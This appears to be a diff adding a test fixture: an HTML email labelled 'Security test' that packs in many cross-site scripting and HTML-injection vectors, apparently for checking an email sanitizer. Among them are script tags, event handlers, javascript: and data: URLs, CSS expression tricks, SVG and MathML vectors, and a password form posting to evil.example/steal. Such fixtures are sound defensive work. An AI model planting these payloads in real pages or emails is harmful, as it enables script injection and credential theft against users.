@@ -1,0 +1,26 @@
+From: Alice Example <alice@example.com>
+To: Bob Example <bob@example.org>
+Subject: Security test
+Date: Tue, 01 Dec 2026 09:36:00 +0000
+Message-ID: <corpus-36@example.com>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=https://evil.example/">
+<style>body{background:url(javascript:alert(1))} .x{width:expression(alert(1))} @import url(https://evil.example/x.css);</style>
+<script>alert(1)</script></head>
+<body onload="alert(1)">
+<p>Hello from the security test.</p>
+<img src="x" onerror="alert(1)">
+<a href="javascript:alert(1)">Click script link</a>
+<a href="  JaVaScRiPt:alert(1)">Mixed case link</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Data link</a>
+<a href="vbscript:msgbox(1)">VB link</a>
+<div style="background-image:url('javascript:alert(1)');behavior:url(x.htc);-moz-binding:url(x.xml#xss)">Styled div</div>
+<svg onload="alert(1)"><script>alert(2)</script><a xlink:href="javascript:alert(3)"><text>svg text</text></a></svg>
+<math><mtext><img src=x onerror=alert(4)></mtext></math>
+<form action="https://evil.example/steal" method="post"><input name="password" type="password"><button formaction="javascript:alert(5)">Log in</button></form>
+<iframe src="https://evil.example/frame"></iframe><object data="x.swf"></object><embed src="x.swf">
+<img src="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+">
+<p>Goodbye from the security test.</p>
+</body></html>
